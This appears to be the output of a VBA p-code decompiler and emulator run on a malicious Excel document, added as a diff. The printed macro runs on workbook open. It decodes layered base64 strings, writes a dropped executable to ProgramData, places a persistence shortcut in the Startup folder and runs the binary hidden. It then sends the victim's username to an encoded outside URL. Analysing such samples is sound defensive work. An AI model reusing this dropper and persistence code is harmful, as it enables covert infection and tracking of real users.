@@ -1,0 +1,182 @@
+PCODE:project                                    , Decode          , project=1 source=4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2
+PCODE:Module1                                   , Decode          , compiled_size=6641, body_size=2688, lines=154, instructions=357
+PCODE:Module1:RoutineWork:0                     , Decompiled      , Sub RoutineWork
+PCODE:Module1:RoutineWork:1                     , Declaration     , naming As String
+PCODE:Module1:RoutineWork:2                     , Decompiled      , naming = "MyBinder"
+PCODE:Module1:RoutineWork:3                     , Declaration     , resolves As String
+PCODE:Module1:RoutineWork:4                     , Decompiled      , resolves = "VVhwd1kxWXliSFZhUnprell6RjRUbUZYVG5saU0wNTJXbTVSZFZSclZsVllSVnA1V1ZjeGJHUXlPWGxoTVhneVRrTTBkMHhxVFhkTmVrVTE="
+PCODE:Module1:RoutineWork:5                     , Declaration     , resolves1 As String
+PCODE:Module1:RoutineWork:6                     , Decompiled      , resolves1 = DecodeBase64(resolves)
+PCODE:Module1:RoutineWork:7                     , Declaration     , resolves2 As String
+PCODE:Module1:RoutineWork:8                     , Decompiled      , resolves2 = DecodeBase64(resolves1)
+PCODE:Module1:RoutineWork:9                     , Declaration     , resolves3 As String
+PCODE:Module1:RoutineWork:10                    , Decompiled      , resolves3 = DecodeBase64(resolves2)
+PCODE:Module1:RoutineWork:11                    , Declaration     , shorts As String
+PCODE:Module1:RoutineWork:12                    , Decompiled      , shorts = "A124"
+PCODE:Module1:RoutineWork:13                    , Declaration     , excavator As String
+PCODE:Module1:RoutineWork:14                    , Decompiled      , excavator = "A183:A185"
+PCODE:Module1:RoutineWork:15                    , Declaration     , domso As String
+PCODE:Module1:RoutineWork:16                    , Decompiled      , domso = "A100"
+PCODE:Module1:RoutineWork:17                    , Decompiled      , If (Dir(resolves3, vbDirectory) = "") Then
+PCODE:Module1:RoutineWork:18                    , Decompiled      , excavator = "A332:A483"
+PCODE:Module1:RoutineWork:19                    , Decompiled      , shorts = "A273"
+PCODE:Module1:RoutineWork:20                    , Decompiled      , naming = "utr"
+PCODE:Module1:RoutineWork:21                    , Decompiled      , Else
+PCODE:Module1:RoutineWork:23                    , Decompiled      , End If
+PCODE:Module1:RoutineWork:26                    , Declaration     , rocketscience As String
+PCODE:Module1:RoutineWork:27                    , Decompiled      , rocketscience = UName()
+PCODE:Module1:RoutineWork:28                    , Declaration     , myWS As String
+PCODE:Module1:RoutineWork:29                    , Declaration     , var As String
+PCODE:Module1:RoutineWork:30                    , Declaration     , var1 As String
+PCODE:Module1:RoutineWork:31                    , Decompiled      , var = Range(shorts).Value
+PCODE:Module1:RoutineWork:35                    , Declaration     , rngList
+PCODE:Module1:RoutineWork:35                    , Declaration     , cl
+PCODE:Module1:RoutineWork:36                    , Declaration     , rngValidationList
+PCODE:Module1:RoutineWork:37                    , Declaration     , strList As String
+PCODE:Module1:RoutineWork:39                    , Decompiled      , rngList = Worksheets("Sheet1").Range(excavator)
+PCODE:Module1:RoutineWork:40                    , Decompiled      , strList = ""
+PCODE:Module1:RoutineWork:41                    , Decompiled      , For Each cl In rngList
+PCODE:Module1:RoutineWork:42                    , Decompiled      , If ((not IsNumeric(cl.Value)) and (not (cl.Value = ""))) Then
+PCODE:Module1:RoutineWork:42                    , Decompiled      , strList = (strList & cl.Value)
+PCODE:Module1:RoutineWork:42                    , Decompiled      , End If
+PCODE:Module1:RoutineWork:42                    , Decompiled      , comment "Add to our Validation List"
+PCODE:Module1:RoutineWork:43                    , Decompiled      , Next
+PCODE:Module1:RoutineWork:44                    , Decompiled      , strList = Mid(strList, 1)
+PCODE:Module1:RoutineWork:44                    , Decompiled      , comment "Chop off leading comma"
+PCODE:Module1:RoutineWork:51                    , Declaration     , distros As Long
+PCODE:Module1:RoutineWork:52                    , Declaration     , daemon_name As String
+PCODE:Module1:RoutineWork:53                    , Declaration     , raymond_davis As String
+PCODE:Module1:RoutineWork:54                    , Declaration     , equations As String
+PCODE:Module1:RoutineWork:55                    , Decompiled      , comment "Dim ext(3) As Byte"
+PCODE:Module1:RoutineWork:56                    , Decompiled      , comment "ext(0) = 46"
+PCODE:Module1:RoutineWork:57                    , Decompiled      , comment "ext(1) = 115"
+PCODE:Module1:RoutineWork:58                    , Decompiled      , comment "ext(2) = 99"
+PCODE:Module1:RoutineWork:59                    , Decompiled      , comment "ext(3) = 114"
+PCODE:Module1:RoutineWork:62                    , Declaration     , baplu As String
+PCODE:Module1:RoutineWork:63                    , Decompiled      , baplu = "VEcxV05GcFJQVDA9"
+PCODE:Module1:RoutineWork:65                    , Declaration     , sion As Byte dimensions=[3]
+PCODE:Module1:RoutineWork:66                    , Decompiled      , sion(0) = 46
+PCODE:Module1:RoutineWork:67                    , Decompiled      , sion(1) = 108
+PCODE:Module1:RoutineWork:68                    , Decompiled      , sion(2) = 110
+PCODE:Module1:RoutineWork:69                    , Decompiled      , sion(3) = 107
+PCODE:Module1:RoutineWork:71                    , Declaration     , dimms3 As String
+PCODE:Module1:RoutineWork:72                    , Decompiled      , dimms3 = DecodeBase64(baplu)
+PCODE:Module1:RoutineWork:74                    , Declaration     , dimms4 As String
+PCODE:Module1:RoutineWork:75                    , Decompiled      , dimms4 = DecodeBase64(dimms3)
+PCODE:Module1:RoutineWork:77                    , Declaration     , dimms5 As String
+PCODE:Module1:RoutineWork:78                    , Decompiled      , dimms5 = DecodeBase64(dimms4)
+PCODE:Module1:RoutineWork:81                    , Declaration     , pieces As String
+PCODE:Module1:RoutineWork:82                    , Decompiled      , pieces = ""
+PCODE:Module1:RoutineWork:83                    , Decompiled      , distros = 0
+PCODE:Module1:RoutineWork:85                    , Decompiled      , daemon_name = (("c:\\programdata\\" + naming) + dimms5)
+PCODE:Module1:RoutineWork:86                    , Decompiled      , raymond_davis = (("C:\\Users\\" & rocketscience) & (("\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\" + naming) + StrConv(sion, vbUnicode)))
+PCODE:Module1:RoutineWork:89                    , Decompiled      , distributor(daemon_name, distros, strList)
+PCODE:Module1:RoutineWork:90                    , Decompiled      , distros = 0
+PCODE:Module1:RoutineWork:91                    , Decompiled      , distributor(raymond_davis, distros, var)
+PCODE:Module1:RoutineWork:93                    , Decompiled      , Shell(daemon_name, vbNormalNoFocus)
+PCODE:Module1:RoutineWork:94                    , Decompiled      , aDataArray = array(("symetric=" + rocketscience), "unsyms=macros", "polls=96")
+PCODE:Module1:RoutineWork:95                    , Decompiled      , sData = Join(aDataArray, "&")
+PCODE:Module1:RoutineWork:97                    , Decompiled      , var5 = DecodeBase64(Range("A100").Value)
+PCODE:Module1:RoutineWork:98                    , Decompiled      , str_ = betterleave(var5, sData)
+PCODE:Module1:RoutineWork:101                   , Decompiled      , End Sub
+PCODE:Module1:distributor:103                   , Decompiled      , Sub distributor
+PCODE:Module1:distributor:105                   , Decompiled      , If ((len Dir(daemon_name)) = 0) Then
+PCODE:Module1:distributor:106                   , Decompiled      , all_addresses = Split(TextBox1, ",")
+PCODE:Module1:distributor:107                   , Decompiled      , Open daemon_name For Binary As #1
+PCODE:Module1:distributor:108                   , Decompiled      , Seek #1, (LOF(1) + 1)
+PCODE:Module1:distributor:109                   , Decompiled      , For distros = LBound(all_addresses) To UBound(all_addresses)
+PCODE:Module1:distributor:110                   , Decompiled      , Put #1, , CByte(all_addresses(distros))
+PCODE:Module1:distributor:111                   , Decompiled      , Next
+PCODE:Module1:distributor:112                   , Decompiled      , Close #1
+PCODE:Module1:distributor:113                   , Decompiled      , End If
+PCODE:Module1:distributor:115                   , Decompiled      , End Sub
+PCODE:Module1:betterleave:118                   , Decompiled      , Function betterleave
+PCODE:Module1:betterleave:120                   , Decompiled      , comment "On Error GoTo Oops"
+PCODE:Module1:betterleave:121                   , Decompiled      , objHTTP = CreateObject("MSXML2.ServerXMLHTTP")
+PCODE:Module1:betterleave:122                   , Decompiled      , URL = Urls
+PCODE:Module1:betterleave:123                   , Decompiled      , objHTTP.Open("POST", URL, false)
+PCODE:Module1:betterleave:124                   , Decompiled      , comment "objHTTP.SetRequestHeader \"User-Agent\", \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.0)\""
+PCODE:Module1:betterleave:125                   , Decompiled      , objHTTP.setRequestHeader("Content-type", "application/x-www-form-urlencoded")
+PCODE:Module1:betterleave:126                   , Decompiled      , comment "objHTTP.SetRequestHeader \"Content-type\", \"application/json\""
+PCODE:Module1:betterleave:127                   , Decompiled      , objHTTP.send((sData))
+PCODE:Module1:betterleave:128                   , Decompiled      , If (objHTTP.Status = "200") Then
+PCODE:Module1:betterleave:129                   , Decompiled      , betterleave = objHTTP.ResponseText
+PCODE:Module1:betterleave:130                   , Decompiled      , Else
+PCODE:Module1:betterleave:131                   , Decompiled      , betterleave = ((("HTTP " & objHTTP.Status) & " ") & objHTTP.StatusText)
+PCODE:Module1:betterleave:132                   , Decompiled      , End If
+PCODE:Module1:betterleave:133                   , Decompiled      , comment "Oops:"
+PCODE:Module1:betterleave:134                   , Decompiled      , comment "    MsgBox (\"Internet Should Be Connected to Read Document\")"
+PCODE:Module1:betterleave:135                   , Decompiled      , End Function
+PCODE:Module1:UName:137                         , Decompiled      , Function UName
+PCODE:Module1:UName:138                         , Decompiled      , UName = Environ("USERNAME")
+PCODE:Module1:UName:139                         , Decompiled      , End Function
+PCODE:Module1:DecodeBase64:141                  , Decompiled      , Function DecodeBase64
+PCODE:Module1:DecodeBase64:142                  , Declaration     , B
+PCODE:Module1:DecodeBase64:143                  , Decompiled      , With CreateObject("Microsoft.XMLDOM").createElement("b64")
+PCODE:Module1:DecodeBase64:144                  , Decompiled      , DataType = "bin.base64"
+PCODE:Module1:DecodeBase64:144                  , Decompiled      , Text = b64
+PCODE:Module1:DecodeBase64:145                  , Decompiled      , B = nodeTypedValue
+PCODE:Module1:DecodeBase64:146                  , Decompiled      , With CreateObject("ADODB.Stream")
+PCODE:Module1:DecodeBase64:147                  , Decompiled      , Open
+PCODE:Module1:DecodeBase64:147                  , Decompiled      , Type = 1
+PCODE:Module1:DecodeBase64:147                  , Decompiled      , Write(B)
+PCODE:Module1:DecodeBase64:147                  , Decompiled      , Position = 0
+PCODE:Module1:DecodeBase64:147                  , Decompiled      , Type = 2
+PCODE:Module1:DecodeBase64:147                  , Decompiled      , Charset = "utf-8"
+PCODE:Module1:DecodeBase64:148                  , Decompiled      , DecodeBase64 = ReadText
+PCODE:Module1:DecodeBase64:149                  , Decompiled      , Close
+PCODE:Module1:DecodeBase64:150                  , Decompiled      , End With
+PCODE:Module1:DecodeBase64:151                  , Decompiled      , End With
+PCODE:Module1:DecodeBase64:152                  , Decompiled      , End Function
+PCODE:Module1:RoutineWork:6                      , StringValue       , resolves -> "VVhwd1kxWXliSFZhUnprell6RjRUbUZYVG5saU0wNTJXbTVSZFZSclZsVllSVnA1V1ZjeGJHUXlPWGxoTVhneVRrTTBkMHhxVFhkTmVrVTE="
+PCODE:Module1:RoutineWork:6                      , CallEvaluation    , DecodeBase64("VVhwd1kxWXliSFZhUnprell6RjRUbUZYVG5saU0wNTJXbTVSZFZSclZsVllSVnA1V1ZjeGJHUXlPWGxoTVhneVRrTTBkMHhxVFhkTmVrVTE=")
+PCODE:Module1:RoutineWork:8                      , CallEvaluation    , DecodeBase64(resolves1)
+PCODE:Module1:RoutineWork:10                     , CallEvaluation    , DecodeBase64(resolves2)
+PCODE:Module1:RoutineWork:39                     , FullEvaluation    , rngList[Excel.Range] -> Worksheets("Sheet1").Range(excavator)
+PCODE:Module1:RoutineWork:44                     , PartialEvaluation , Mid(strList, 1)
+PCODE:Module1:RoutineWork:72                     , StringValue       , baplu -> "VEcxV05GcFJQVDA9"
+PCODE:Module1:RoutineWork:72                     , CallEvaluation    , DecodeBase64("VEcxV05GcFJQVDA9")
+PCODE:Module1:RoutineWork:75                     , CallEvaluation    , DecodeBase64(dimms3)
+PCODE:Module1:RoutineWork:78                     , CallEvaluation    , DecodeBase64(dimms4)
+PCODE:Module1:RoutineWork:89                     , FullEvaluation    , distros -> 0
+PCODE:Module1:RoutineWork:89                     , CallEvaluation    , distributor(daemon_name, 0, strList)
+PCODE:Module1:RoutineWork:91                     , StringValue       , var -> "76,0,0,0,1,20,2,0,0,0,0,0,192,0,0,0,0,0,0,70,155,0,8,0,32,32,0,0,107,169,29,196,205,93,215,1,61,108,168,199,205,93,215,1,43,78,104,63,48,94,215,1,0,42,24,0,0,0,0,0,1,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,229,0,20,0,31,80,224,79,208,32,234,58,105,16,162,216,8,0,43,48,48,157,25,0,47,67,58,92,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,96,0,49,0,0,0,0,0,201,82,22,77,18,32,80,82,79,71,82,65,126,51,0,0,72,0,9,0,4,0,239,190,135,79,219,73,202,82,105,60,46,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,153,253,162,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,0,0,24,0,86,0,50,0,0,42,24,0,202,82,220,156,32,32,117,116,114,46,101,120,101,0,64,0,9,0,4,0,239,190,202,82,189,62,202,82,189,62,46,0,0,0,84,35,1,0,0,0,25,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,213,57,214,0,117,0,116,0,114,0,46,0,101,0,120,0,101,0,0,0,22,0,0,0,69,0,0,0,28,0,0,0,1,0,0,0,28,0,0,0,45,0,0,0,0,0,0,0,68,0,0,0,17,0,0,0,3,0,0,0,206,0,198,188,16,0,0,0,0,67,58,92,80,114,111,103,114,97,109,68,97,116,97,92,117,116,114,46,101,120,101,0,0,28,0,46,0,46,0,92,0,46,0,46,0,92,0,46,0,46,0,92,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,92,0,117,0,116,0,114,0,46,0,101,0,120,0,101,0,14,0,67,0,58,0,92,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,96,0,0,0,3,0,0,160,88,0,0,0,0,0,0,0,100,101,115,107,116,111,112,45,106,52,117,57,105,50,98,0,72,43,97,194,45,145,160,70,161,20,124,63,105,133,118,45,201,68,159,142,251,200,235,17,146,50,0,80,86,192,0,8,72,43,97,194,45,145,160,70,161,20,124,63,105,133,118,45,201,68,159,142,251,200,235,17,146,50,0,80,86,192,0,8,152,1,0,0,9,0,0,160,81,0,0,0,49,83,80,83,237,48,189,218,67,0,137,71,167,248,208,19,164,115,102,34,53,0,0,0,100,0,0,0,0,31,0,0,0,17,0,0,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,32,0,40,0,67,0,58,0,41,0,0,0,0,0,0,0,0,0,165,0,0,0,49,83,80,83,48,241,37,183,239,71,26,16,165,241,2,96,140,158,235,172,33,0,0,0,10,0,0,0,0,31,0,0,0,8,0,0,0,117,0,116,0,114,0,46,0,101,0,120,0,101,0,0,0,21,0,0,0,15,0,0,0,0,64,0,0,0,0,239,171,196,205,93,215,1,21,0,0,0,12,0,0,0,0,21,0,0,0,0,42,24,0,0,0,0,0,41,0,0,0,4,0,0,0,0,31,0,0,0,12,0,0,0,65,0,112,0,112,0,108,0,105,0,99,0,97,0,116,0,105,0,111,0,110,0,0,0,21,0,0,0,14,0,0,0,0,64,0,0,0,43,78,104,63,48,94,215,1,0,0,0,0,93,0,0,0,49,83,80,83,166,106,99,40,61,149,210,17,181,214,0,192,79,217,24,208,65,0,0,0,30,0,0,0,0,31,0,0,0,23,0,0,0,67,0,58,0,92,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,92,0,117,0,116,0,114,0,46,0,101,0,120,0,101,0,0,0,0,0,0,0,0,0,57,0,0,0,49,83,80,83,177,22,109,68,173,141,112,72,167,72,64,46,164,61,120,140,29,0,0,0,104,0,0,0,0,72,0,0,0,192,26,206,143,0,0,0,0,0,0,80,31,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0"
+PCODE:Module1:RoutineWork:91                     , StringValue       , raymond_davis -> "C:\\Users\\Public\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\utr.lnk"
+PCODE:Module1:RoutineWork:91                     , CallEvaluation    , distributor("C:\\Users\\Public\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\utr.lnk", 0, "76,0,0,0,1,20,2,0,0,0,0,0,192,0,0,0,0,0,0,70,155,0,8,0,32,32,0,0,107,169,29,196,205,93,215,1,61,108,168,199,205,93,215,1,43,78,104,63,48,94,215,1,0,42,24,0,0,0,0,0,1,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,229,0,20,0,31,80,224,79,208,32,234,58,105,16,162,216,8,0,43,48,48,157,25,0,47,67,58,92,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,96,0,49,0,0,0,0,0,201,82,22,77,18,32,80,82,79,71,82,65,126,51,0,0,72,0,9,0,4,0,239,190,135,79,219,73,202,82,105,60,46,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,153,253,162,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,0,0,24,0,86,0,50,0,0,42,24,0,202,82,220,156,32,32,117,116,114,46,101,120,101,0,64,0,9,0,4,0,239,190,202,82,189,62,202,82,189,62,46,0,0,0,84,35,1,0,0,0,25,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,213,57,214,0,117,0,116,0,114,0,46,0,101,0,120,0,101,0,0,0,22,0,0,0,69,0,0,0,28,0,0,0,1,0,0,0,28,0,0,0,45,0,0,0,0,0,0,0,68,0,0,0,17,0,0,0,3,0,0,0,206,0,198,188,16,0,0,0,0,67,58,92,80,114,111,103,114,97,109,68,97,116,97,92,117,116,114,46,101,120,101,0,0,28,0,46,0,46,0,92,0,46,0,46,0,92,0,46,0,46,0,92,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,92,0,117,0,116,0,114,0,46,0,101,0,120,0,101,0,14,0,67,0,58,0,92,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,96,0,0,0,3,0,0,160,88,0,0,0,0,0,0,0,100,101,115,107,116,111,112,45,106,52,117,57,105,50,98,0,72,43,97,194,45,145,160,70,161,20,124,63,105,133,118,45,201,68,159,142,251,200,235,17,146,50,0,80,86,192,0,8,72,43,97,194,45,145,160,70,161,20,124,63,105,133,118,45,201,68,159,142,251,200,235,17,146,50,0,80,86,192,0,8,152,1,0,0,9,0,0,160,81,0,0,0,49,83,80,83,237,48,189,218,67,0,137,71,167,248,208,19,164,115,102,34,53,0,0,0,100,0,0,0,0,31,0,0,0,17,0,0,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,32,0,40,0,67,0,58,0,41,0,0,0,0,0,0,0,0,0,165,0,0,0,49,83,80,83,48,241,37,183,239,71,26,16,165,241,2,96,140,158,235,172,33,0,0,0,10,0,0,0,0,31,0,0,0,8,0,0,0,117,0,116,0,114,0,46,0,101,0,120,0,101,0,0,0,21,0,0,0,15,0,0,0,0,64,0,0,0,0,239,171,196,205,93,215,1,21,0,0,0,12,0,0,0,0,21,0,0,0,0,42,24,0,0,0,0,0,41,0,0,0,4,0,0,0,0,31,0,0,0,12,0,0,0,65,0,112,0,112,0,108,0,105,0,99,0,97,0,116,0,105,0,111,0,110,0,0,0,21,0,0,0,14,0,0,0,0,64,0,0,0,43,78,104,63,48,94,215,1,0,0,0,0,93,0,0,0,49,83,80,83,166,106,99,40,61,149,210,17,181,214,0,192,79,217,24,208,65,0,0,0,30,0,0,0,0,31,0,0,0,23,0,0,0,67,0,58,0,92,0,80,0,114,0,111,0,103,0,114,0,97,0,109,0,68,0,97,0,116,0,97,0,92,0,117,0,116,0,114,0,46,0,101,0,120,0,101,0,0,0,0,0,0,0,0,0,57,0,0,0,49,83,80,83,177,22,109,68,173,141,112,72,167,72,64,46,164,61,120,140,29,0,0,0,104,0,0,0,0,72,0,0,0,192,26,206,143,0,0,0,0,0,0,80,31,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0")
+PCODE:Module1:RoutineWork:93                     , HostAction        , Shell(daemon_name, vbNormalNoFocus)
+PCODE:Module1:RoutineWork:95                     , PartialEvaluation , Join(aDataArray, "&")
+PCODE:Module1:RoutineWork:97                     , CallEvaluation    , DecodeBase64("aHR0cDovL2l3ZXN0Y2xvdWQuY29tL1BpY2tAV2hhdHNvZXZlci9NYWMucGhw")
+PCODE:Module1:RoutineWork:98                     , CallEvaluation    , betterleave(var5, sData)
+PCODE:Module1:distributor:106                    , PartialEvaluation , Split(TextBox1, ",")
+PCODE:Module1:distributor:112                    , HostAction        , Close #1
+PCODE:Module1:betterleave:121                    , FullEvaluation    , objHTTP -> CreateObject("MSXML2.ServerXMLHTTP")
+PCODE:Module1:betterleave:123                    , HostAction        , objHTTP[MSXML2.ServerXMLHTTP].Open("POST", URL, 0)
+PCODE:Module1:betterleave:125                    , HostAction        , objHTTP[MSXML2.ServerXMLHTTP].setRequestHeader("Content-type", "application/x-www-form-urlencoded")
+PCODE:Module1:betterleave:127                    , HostAction        , objHTTP[MSXML2.ServerXMLHTTP].send((sData))
+PCODE:Module1:UName:138                          , StringValue       , UName -> "Public"
+PCODE:Module1:UName:138                          , EnvEmulation      , Environ("USERNAME") -> "Public"
+PCODE:Module1:DecodeBase64:147                   , HostAction        , CreateObject("ADODB.Stream").Open()
+PCODE:Module1:DecodeBase64:147                   , HostAction        , CreateObject("ADODB.Stream").Write(B)
+PCODE:Module1:DecodeBase64:149                   , HostAction        , CreateObject("ADODB.Stream").Close()
+PCODE:ThisWorkbook                              , Decode          , compiled_size=1678, body_size=384, lines=16, instructions=20
+PCODE:ThisWorkbook:workbook_open:0              , Decompiled      , Sub workbook_open
+PCODE:ThisWorkbook:workbook_open:1              , Decompiled      , comment "Call ConnectToSocket"
+PCODE:ThisWorkbook:workbook_open:2              , Decompiled      , comment "Call StartIt"
+PCODE:ThisWorkbook:workbook_open:3              , Decompiled      , comment "Call Get_hostname"
+PCODE:ThisWorkbook:workbook_open:4              , Decompiled      , comment "x = OpenSocket(Hostname$, ScpiPort)"
+PCODE:ThisWorkbook:workbook_open:8              , Declaration     , var10 As Integer
+PCODE:ThisWorkbook:workbook_open:9              , Decompiled      , var10 = 10
+PCODE:ThisWorkbook:workbook_open:10             , Decompiled      , If (var10 = 10) Then
+PCODE:ThisWorkbook:workbook_open:11             , Decompiled      , Sheet1.Activate
+PCODE:ThisWorkbook:workbook_open:12             , Decompiled      , RoutineWork()
+PCODE:ThisWorkbook:workbook_open:13             , Decompiled      , Sheet4.Copy
+PCODE:ThisWorkbook:workbook_open:14             , Decompiled      , End If
+PCODE:ThisWorkbook:workbook_open:15             , Decompiled      , End Sub
+PCODE:ThisWorkbook:workbook_open:11              , PartialEvaluation , Sheet1.Activate
+PCODE:ThisWorkbook:workbook_open:12              , PartialEvaluation , RoutineWork()
+PCODE:ThisWorkbook:workbook_open:13              , PartialEvaluation , Sheet4.Copy
+PCODE:Sheet1                                    , Decode          , compiled_size=969, body_size=160, lines=1, instructions=1
+PCODE:Sheet2                                    , Decode          , compiled_size=969, body_size=160, lines=1, instructions=1
+PCODE:Sheet3                                    , Decode          , compiled_size=969, body_size=160, lines=1, instructions=1
+PCODE:Sheet4                                    , Decode          , compiled_size=969, body_size=160, lines=1, instructions=1
+PCODE:UserForm1                                 , Decode          , compiled_size=1101, body_size=160, lines=1, instructions=1
